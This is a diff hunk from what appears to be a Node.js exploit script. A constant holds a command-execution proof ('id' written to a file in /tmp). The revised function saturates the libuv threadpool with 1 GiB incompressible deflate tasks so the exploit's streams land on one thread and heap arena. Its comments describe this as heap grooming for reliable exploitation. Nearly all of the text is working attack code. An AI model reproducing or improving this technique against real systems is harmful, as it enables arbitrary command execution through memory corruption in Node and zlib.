@@ -23,18 +23,23 @@ const CMD = 'id>/tmp/dproof';
 // recreating single-arena layout determinism WITHOUT UV_THREADPOOL_SIZE=1.
 const NTHREADS = 4;  // default libuv threadpool size
 function monopolize() {
-  // Occupy NTHREADS-1 threads each with ONE long-running deflate task (a single large
-  // incompressible write runs as a single threadpool task with no inter-task gap, so the
-  // thread is held continuously). Resolve only once every blocker has produced output
-  // (i.e. claimed a distinct thread). Exploit streams then serialize onto the remaining
-  // thread/arena. RAM is plentiful; the task just needs to outlive the grooming window.
+  // Occupy NTHREADS-1 threads, each with ONE long-running deflate task: a single large
+  // INCOMPRESSIBLE write (random bytes) is one threadpool task with no inter-task gap, so
+  // the thread is held continuously for seconds. Re-fed small writes leave gaps between
+  // tasks that the exploit's streams can interleave into (fatal under a debugger's slower
+  // scheduling). Buffers are allocated once and reused; random content forces deflate to
+  // do maximal work per byte. Resolve only once every blocker has produced output (i.e.
+  // claimed a distinct thread). Exploit streams then serialize onto the remaining
+  // thread/arena.
+  const crypto = require('node:crypto');
   return new Promise((resolve) => {
     let started = 0;
     const blockers = [];
     for (let i = 0; i < NTHREADS - 1; i++) {
       const b = zlib.createDeflateRaw({ memLevel: 8 });
       b.on('data', () => {});            // consume output -> no backpressure stall
-      const pump = () => { b.write(Buffer.alloc(32 * 1024 * 1024, i + 1), pump); };
+      const buf = crypto.randomBytes(1024 * 1024 * 1024);   // 1 GiB, incompressible
+      const pump = () => { b.write(buf, pump); };
       b.resume();
       b.once('data', () => { if (++started === NTHREADS - 1) resolve(blockers); });
       pump();
